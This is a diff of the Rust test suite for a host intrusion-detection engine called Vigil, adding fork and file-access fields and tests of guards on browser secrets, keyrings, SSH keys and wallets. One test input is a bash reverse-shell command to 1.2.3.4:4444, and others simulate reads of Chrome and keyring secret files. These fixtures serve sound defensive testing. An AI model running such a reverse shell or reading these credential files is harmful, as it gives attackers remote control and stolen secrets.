@@ -66,7 +66,7 @@ fn attack(e: &mut Engine, cg: u64) -> Vec<ToResponder> {
     let snap = |pid, parent, path: &str, cg| ev(k(pid), cg, EventKind::Snapshot(SnapshotEvent { parent: k(parent), image: image(path), argv: vec![path.into()], argv_truncated: false }));
     out.extend(e.on_event(snap(1, 0, "/usr/lib/systemd/systemd", 1), 1));
     out.extend(e.on_event(snap(10, 1, "/usr/sbin/nginx", cg), 2));
-    out.extend(e.on_event(ev(k(10), cg, EventKind::Fork(ForkEvent { child: k(11) })), 3));
+    out.extend(e.on_event(ev(k(10), cg, EventKind::Fork(ForkEvent { child: k(11), shares: false })), 3));
     out.extend(e.on_event(
         ev(k(11), cg, EventKind::Exec(ExecEvent {
             filename: "/bin/bash".into(),
@@ -345,7 +345,7 @@ fn secrets_in_argv_never_reach_the_decision_log() {
     let mut e = env.engine();
     let snap = |pid, parent, path: &str, cg| ev(k(pid), cg, EventKind::Snapshot(SnapshotEvent { parent: k(parent), image: image(path), argv: vec![path.into()], argv_truncated: false }));
     e.on_event(snap(10, 1, "/usr/sbin/nginx", env.service_cg), 1);
-    e.on_event(ev(k(10), env.service_cg, EventKind::Fork(ForkEvent { child: k(11) })), 2);
+    e.on_event(ev(k(10), env.service_cg, EventKind::Fork(ForkEvent { child: k(11), shares: false })), 2);
     e.on_event(
         ev(k(11), env.service_cg, EventKind::Exec(ExecEvent {
             filename: "/bin/bash".into(),
@@ -488,7 +488,7 @@ fn processes_running_at_start_are_judged_once_and_only_reported() {
     cmds.extend(e.on_event(snap_ev(10, 1, "/usr/sbin/nginx", &["nginx"], cg), 3));
     assert!(decisions(&mut e).is_empty(), "judged only when the snapshot is complete");
     // The first live event ends the snapshot.
-    cmds.extend(e.on_event(ev(k(10), cg, EventKind::Fork(ForkEvent { child: k(11) })), 4));
+    cmds.extend(e.on_event(ev(k(10), cg, EventKind::Fork(ForkEvent { child: k(11), shares: false })), 4));
     assert!(executes(&cmds).is_empty(), "notify only: {cmds:?}");
     let recs: Vec<serde_json::Value> = decisions(&mut e).into_iter().filter(|r| r["kind"] == "decision").collect();
     assert_eq!(recs.len(), 1, "{recs:?}");
@@ -500,7 +500,7 @@ fn processes_running_at_start_are_judged_once_and_only_reported() {
     assert!(recs[0]["summary"]["tr"].as_str().unwrap().starts_with("Vigil başladığında zaten çalışıyordu"), "{}", recs[0]["summary"]);
     // A sensor restart sends the snapshot again: nothing new.
     e.on_event(snap_ev(5, 10, "/usr/bin/bash", &["bash", "-c", "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1"], cg), 5);
-    e.on_event(ev(k(10), cg, EventKind::Fork(ForkEvent { child: k(12) })), 6);
+    e.on_event(ev(k(10), cg, EventKind::Fork(ForkEvent { child: k(12), shares: false })), 6);
     assert_eq!(decisions(&mut e).into_iter().filter(|r| r["kind"] == "decision").count(), 1);
 }
 
@@ -615,7 +615,7 @@ fn generators_in_systemds_own_cgroup_are_trusted() {
         let mut img = image("/usr/libexec/netplan/generate");
         (img.flags.other_mnt_ns, img.flags.sandbox) = (true, true);
         e.on_event(ev(k(60), id, EventKind::Snapshot(SnapshotEvent { parent: k(1), image: img, argv: vec!["generate".into()], argv_truncated: false })), 1);
-        let unit = FileAccessEvent { file: FileKey { dev: 1, ino: 5, generation: 0, ctime_sec: 0, ctime_nsec: 0, subvol: 0 }, path: "/run/systemd/system/x.service".into(), class: "system_parts".into(), write: true, op: Default::default() };
+        let unit = FileAccessEvent { file: FileKey { dev: 1, ino: 5, generation: 0, ctime_sec: 0, ctime_nsec: 0, subvol: 0 }, path: "/run/systemd/system/x.service".into(), class: "system_parts".into(), write: true, op: Default::default(), denied: false };
         e.on_event(ev(k(60), id, EventKind::FileAccess(unit)), 2);
         let n = decisions(&mut e).iter().filter(|r| r["kind"] == "decision" && r.to_string().contains("system_start_changed")).count();
         assert_eq!(n, reported, "{cg}");
@@ -1028,7 +1028,7 @@ fn a_server_running_many_techniques_is_contained_every_time() {
     let mut frozen = 0;
     for i in 0..12u32 {
         let pid = 100 + i;
-        e.on_event(ev(k(10), env.service_cg, EventKind::Fork(ForkEvent { child: k(pid) })), 3 + u64::from(i) * 10);
+        e.on_event(ev(k(10), env.service_cg, EventKind::Fork(ForkEvent { child: k(pid), shares: false })), 3 + u64::from(i) * 10);
         let cmds = e.on_event(
             ev(k(pid), env.service_cg, EventKind::Exec(ExecEvent {
                 filename: "/bin/bash".into(),
@@ -1057,7 +1057,7 @@ fn a_server_payload_in_tmp_is_quarantined_by_path() {
     let snap = |pid: u32, parent: u32, path: &str, cg| ev(k(pid), cg, EventKind::Snapshot(SnapshotEvent { parent: k(parent), image: image(path), argv: vec![path.into()], argv_truncated: false }));
     e.on_event(snap(1, 0, "/usr/lib/systemd/systemd", 1), 1);
     e.on_event(snap(10, 1, "/usr/sbin/nginx", env.service_cg), 2);
-    e.on_event(ev(k(10), env.service_cg, EventKind::Fork(ForkEvent { child: k(11) })), 3);
+    e.on_event(ev(k(10), env.service_cg, EventKind::Fork(ForkEvent { child: k(11), shares: false })), 3);
     let mut img = image("/tmp/payload");
     img.file.ino = 4242;
     let cmds = e.on_event(
@@ -1502,7 +1502,7 @@ fn a_held_action_runs_when_the_owner_approves_it() {
         let FromCore::Case { case: c } = e.handle_api(ToCore::Case { id: case }, 0).replies.remove(0) else { panic!() };
         c["processes"].as_array().unwrap().iter().any(|p| p["pid"] == 400 + i)
     }).unwrap();
-    e.on_event(ev(k(pid), env.service_cg, EventKind::Fork(ForkEvent { child: k(900) })), 1000);
+    e.on_event(ev(k(pid), env.service_cg, EventKind::Fork(ForkEvent { child: k(900), shares: false })), 1000);
     // The view socket cannot approve.
     assert!(e.handle_view_api(ToCore::Approve { action_id: Some(id.clone()), case: None }, 1000).commands.is_empty());
     let out = e.handle_api(ToCore::As { uid: 1000, via: "pkexec".into(), req: Box::new(ToCore::Approve { action_id: Some(id.clone()), case: None }) }, 0);
@@ -1558,7 +1558,7 @@ fn an_approval_never_takes_the_owners_session_with_it() {
     let (case, id) = held(&mut e)[0].clone();
     let FromCore::Case { case: c } = e.handle_api(ToCore::Case { id: case }, 0).replies.remove(0) else { panic!() };
     let pid = c["processes"].as_array().unwrap().iter().filter_map(|p| p["pid"].as_u64()).find(|p| *p >= 400).unwrap() as u32;
-    e.on_event(ev(k(pid), env.service_cg, EventKind::Fork(ForkEvent { child: k(900) })), 1000);
+    e.on_event(ev(k(pid), env.service_cg, EventKind::Fork(ForkEvent { child: k(900), shares: false })), 1000);
     e.set_session_leaders(vec![900]);
     let out = e.handle_api(ToCore::Approve { action_id: Some(id.clone()), case: None }, 0);
     assert!(matches!(&out.replies[0], FromCore::Error { message } if message.contains("pid 900")), "{:?}", out.replies);
@@ -1825,7 +1825,7 @@ fn a_script_above_the_reader_is_stopped_but_nothing_protected() {
         snap(31, 30, "/usr/bin/sleep", &["sleep"]);
         snap(40, 30, "/usr/bin/cat", &["cat", "key"]);
         e.set_session_leaders(leaders);
-        let file = FileAccessEvent { file: image("k").file, path: "/home/u/.config/google-chrome/Local State".into(), class: "browser_secrets".into(), write: false, op: Default::default() };
+        let file = FileAccessEvent { file: image("k").file, path: "/home/u/.config/google-chrome/Local State".into(), class: "browser_secrets".into(), write: false, op: Default::default(), denied: false };
         let ex = executes(&e.on_event(ev(k(40), 1, EventKind::FileAccess(file)), 5));
         // Two rules, so two freezes in one case: together they count.
         let (mut targets, mut scripts) = (Vec::new(), Vec::new());
@@ -1847,4 +1847,64 @@ fn a_script_above_the_reader_is_stopped_but_nothing_protected() {
     // The owner's session runs below it: only the reader and its script.
     assert_eq!(run(vec![31]), (vec![40], vec![30]));
     assert_eq!(run(vec![30]), (vec![31, 40], vec![]));
+}
+
+fn guarded(e: &Engine) -> Vec<String> {
+    let mut v: Vec<String> = e.guards().into_iter().map(|g| g.class).collect();
+    v.sort();
+    v
+}
+
+#[test]
+fn secrets_are_refused_only_when_vigil_may_act() {
+    let env = Env::new("guards", "mode = \"enforce\"\n", "");
+    let mut e = env.engine();
+    assert_eq!(guarded(&e), ["browser_secrets", "keyrings", "ssh_keys", "wallets"]);
+    // People look at their own keys on desktops.
+    e.set_profile("desktop", 0).unwrap();
+    assert_eq!(guarded(&e), ["browser_secrets", "keyrings", "wallets"]);
+    e.set_ceiling("notify", 0).unwrap();
+    assert!(guarded(&e).is_empty());
+    e.set_ceiling("contain", 0).unwrap();
+    assert_eq!(guarded(&e).len(), 3);
+    e.panic_off(0).unwrap();
+    assert!(guarded(&e).is_empty(), "shadow mode refuses nothing");
+}
+
+#[test]
+fn a_rule_the_owner_softened_refuses_nothing() {
+    let env = Env::new("guards-soft", "mode = \"enforce\"\n", "");
+    std::fs::create_dir_all(env.etc().join("rules.d")).unwrap();
+    std::fs::write(env.etc().join("rules.d/a.toml"), "notify_only = [\"browser_secrets_read\"]\ndisable = [\"wallet_read\"]\n[lists]\nkeyring_tools = [\"/usr/bin/mine\"]\n").unwrap();
+    let e = env.engine();
+    assert_eq!(guarded(&e), ["keyrings", "ssh_keys"]);
+    let g = e.guards().into_iter().find(|g| g.class == "keyrings").unwrap();
+    assert!(g.readers.iter().any(|r| r == "/usr/bin/mine") && g.above.iter().any(|r| r == "/usr/bin/pass"), "{g:?}");
+}
+
+#[test]
+fn the_owners_exceptions_may_open_the_file_too() {
+    let env = Env::new("guards-exc", "mode = \"enforce\"\n", "");
+    let mut e = env.engine();
+    let out = e.handle_api(ToCore::AddException { case: None, rule: "keyring_read".into(), exe: Some("/usr/bin/true".into()), note: String::new() }, 0);
+    assert!(!matches!(out.replies[0], FromCore::Error { .. }), "{:?}", out.replies);
+    let of = |e: &Engine, c: &str| e.guards().into_iter().find(|g| g.class == c).unwrap();
+    assert!(of(&e, "keyrings").readers.iter().any(|r| r == "/usr/bin/true"));
+    assert!(!of(&e, "wallets").readers.iter().any(|r| r == "/usr/bin/true"));
+    assert!(!of(&e, "keyrings").above.iter().any(|r| r == "/usr/bin/true"), "for the program itself, not for what it starts");
+}
+
+#[test]
+fn a_refusal_the_rules_do_not_want_is_told() {
+    let env = Env::new("mistake", "mode = \"enforce\"\n", "");
+    let mut e = env.engine();
+    let open = |pid| ev(k(pid), 1, EventKind::FileAccess(FileAccessEvent { file: image("k").file, path: "/home/u/.local/share/keyrings/login.keyring".into(), class: "keyrings".into(), write: false, op: Default::default(), denied: true }));
+    let snap = |pid, path: &str| ev(k(pid), 1, EventKind::Snapshot(SnapshotEvent { parent: k(1), image: image(path), argv: vec![path.into()], argv_truncated: false }));
+    let alarms = |e: &mut Engine| decisions(e).iter().filter(|r| r["alarm"] == "refused_by_mistake").count();
+    e.on_event(snap(10, "/usr/bin/python3"), 1);
+    e.on_event(open(10), 2);
+    assert_eq!(alarms(&mut e), 0, "a thief");
+    e.on_event(snap(11, "/usr/bin/gpg-agent"), 3);
+    e.on_event(open(11), 4);
+    assert_eq!(alarms(&mut e), 1);
 }
